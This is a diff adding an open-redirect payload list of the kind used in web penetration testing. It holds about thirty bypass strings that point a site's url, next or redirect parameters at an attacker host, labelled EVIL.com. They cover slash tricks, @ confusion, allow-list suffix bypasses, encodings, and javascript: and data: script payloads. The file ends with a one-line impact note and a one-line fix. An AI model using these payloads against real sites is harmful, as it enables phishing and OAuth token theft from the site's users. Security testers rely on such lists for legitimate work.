@@ -1,0 +1,43 @@
+# Open redirect. Inject into url/next/return/redirect/dest params. EVIL = a host you control.
+
+## --- straightforward ---
+https://EVIL.com
+http://EVIL.com
+//EVIL.com
+///EVIL.com
+////EVIL.com
+
+## --- slash/backslash tricks (defeat naive "must start with /" checks) ---
+/\EVIL.com
+/\/EVIL.com
+\/\/EVIL.com
+/%2f%2fEVIL.com
+/%5cEVIL.com
+https:/EVIL.com
+https:EVIL.com
+
+## --- @ and credential confusion (host becomes EVIL.com) ---
+https://WHITELISTED.com@EVIL.com
+https://WHITELISTED.com%40EVIL.com
+https://EVIL.com\@WHITELISTED.com
+
+## --- whitelist substring/suffix bypass ---
+https://WHITELISTED.com.EVIL.com
+https://EVIL.com/WHITELISTED.com
+https://EVIL.com?WHITELISTED.com
+https://EVIL.com#WHITELISTED.com
+https://EVILWHITELISTED.com
+
+## --- encoding ---
+https%3A%2F%2FEVIL.com
+%2F%2FEVIL.com
+/%09/EVIL.com
+/%0d/EVIL.com
+https://EVIL%E3%80%82com         # unicode dot
+
+## --- protocol / scheme abuse (if it ends up in href/location) ---
+javascript:alert(document.domain)
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+
+# Impact: phishing, and OAuth/SSO redirect_uri token theft (highest value).
+# Fix: allow-list exact absolute URLs or use server-side keys mapped to paths.
